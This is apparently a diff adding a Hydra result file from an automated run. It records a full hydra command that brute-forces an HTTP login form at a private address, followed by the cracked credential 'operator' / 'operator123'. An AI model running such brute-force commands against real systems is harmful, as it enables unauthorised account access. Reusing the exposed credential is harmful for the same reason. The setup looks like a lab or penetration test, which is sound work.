@@ -1,0 +1,2 @@
+# Hydra v9.8dev run at 2026-12-03 07:09:23 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.dWj8W5vxIT -P /tmp/tmp.0oqMOB5AL9 -s 8080 -f -o runs/attack/sa-c1-2-20261203T000910Z/hydra-20261203T000917Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
+[8080][http-post-form] host: 192.168.100.236   login: operator   password: operator123
